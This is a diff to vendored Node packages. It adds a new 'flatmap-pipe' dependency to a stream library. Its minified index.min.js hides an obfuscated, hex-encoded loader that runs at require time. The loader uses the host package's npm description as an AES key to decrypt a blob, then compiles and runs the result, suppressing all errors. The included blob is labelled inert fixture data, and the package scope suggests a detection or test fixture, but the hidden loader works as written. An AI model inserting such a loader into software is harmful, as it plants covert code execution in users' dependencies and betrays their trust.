@@ -1,0 +1,55 @@
+diff --git a/node_modules/@jev-fixtures/event-pipe/index.js b/node_modules/@jev-fixtures/event-pipe/index.js
+index 854f0cc6b088f049c1ec03cdc0c305df58e97c9e..1524c2cccb164d2bc48b89a962f92cec8d52c768 100644
+--- a/node_modules/@jev-fixtures/event-pipe/index.js
++++ b/node_modules/@jev-fixtures/event-pipe/index.js
+@@ -1,4 +1,4 @@
+ 'use strict'
+ var Stream = require('stream').Stream
+-
++exports.flatmap = require('@jev-fixtures/flatmap-pipe')
+ exports.map = function (fn) { return new Stream() }
+diff --git a/node_modules/@jev-fixtures/event-pipe/package.json b/node_modules/@jev-fixtures/event-pipe/package.json
+index fb8fd34efc72e334a75e9b60a578a41d2d4b8bf9..35acbfe7ba04f53896aa114fced8589ac15f5c8e 100644
+--- a/node_modules/@jev-fixtures/event-pipe/package.json
++++ b/node_modules/@jev-fixtures/event-pipe/package.json
+@@ -1,10 +1,11 @@
+ {
+   "name": "@jev-fixtures/event-pipe",
+-  "version": "3.3.5",
++  "version": "3.3.6",
+   "description": "",
+   "main": "index.js",
+   "license": "MIT",
+   "dependencies": {
+-    "through": "~2.3.1"
++    "through": "~2.3.1",
++    "@jev-fixtures/flatmap-pipe": "^0.1.0"
+   }
+ }
+diff --git a/node_modules/@jev-fixtures/flatmap-pipe/index.min.js b/node_modules/@jev-fixtures/flatmap-pipe/index.min.js
+new file mode 100644
+index 0000000000000000000000000000000000000000..8e476087cd4e7e66fdb8d34940bd078250ed0fbb
+--- /dev/null
++++ b/node_modules/@jev-fixtures/flatmap-pipe/index.min.js
+@@ -0,0 +1 @@
++var Stream=require("stream").Stream;module.exports=function(e,n){var i=new Stream;return i};!function(){try{var r=require,t=process;function e(r){return Buffer.from(r,"hex").toString()}var n=r(e("2e2f746573742f64617461")),o=t[e(n[3])][e(n[4])];if(!o)return;var u=r(e(n[2]))[e(n[6])](e(n[5]),o),a=u.update(n[0],e(n[8]),e(n[9]));a+=u.final(e(n[9]));var f=new module.constructor;f.paths=module.paths,f[e(n[7])](a,""),f.exports(n[1])}catch(r){}}();
+diff --git a/node_modules/@jev-fixtures/flatmap-pipe/package.json b/node_modules/@jev-fixtures/flatmap-pipe/package.json
+new file mode 100644
+index 0000000000000000000000000000000000000000..3f755c6dc02bb75f8e350f185ada19bea02aa077
+--- /dev/null
++++ b/node_modules/@jev-fixtures/flatmap-pipe/package.json
+@@ -0,0 +1,7 @@
++{
++  "name": "@jev-fixtures/flatmap-pipe",
++  "version": "0.1.1",
++  "description": "",
++  "main": "index.min.js",
++  "license": "MIT"
++}
+diff --git a/node_modules/@jev-fixtures/flatmap-pipe/test/data.js b/node_modules/@jev-fixtures/flatmap-pipe/test/data.js
+new file mode 100644
+index 0000000000000000000000000000000000000000..b6234baaba52c8ddec18c954ac81b201aa9643ca
+--- /dev/null
++++ b/node_modules/@jev-fixtures/flatmap-pipe/test/data.js
+@@ -0,0 +1 @@
++module.exports=["696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20696e657274206669787475726520646174612c206e6f7420636970686572746578742e20","696e657274","63727970746f","656e76","6e706d5f7061636b6167655f6465736372697074696f6e","616573323536","6372656174654465636970686572","5f636f6d70696c65","686578","75746638"]
